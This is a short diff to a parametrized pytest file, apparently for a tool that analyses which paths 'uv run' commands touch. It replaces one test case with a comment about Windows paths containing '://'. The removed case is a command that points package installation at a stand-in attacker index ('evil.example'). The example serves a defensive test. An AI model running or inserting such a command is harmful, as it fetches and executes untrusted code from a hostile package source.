@@ -335,7 +335,8 @@ def test_the_cache_directory_is_written_the_others_are_read() -> None:
 @pytest.mark.parametrize(
     ("line", "absent"),
     [
-        ("uv run --find-links https://evil.example/simple pytest", "evil.example"),
+        # (revision 55: a value with ``://`` is a path as well, ``C://Users/...`` is one on
+        # Windows; test_m4_rev55_review_fixes.py)
         ("uv run --with-requirements - pytest", "/-"),
         ("uv run --env-file '' pytest", "//"),
         ("uv run --with rich pytest", "rich"),
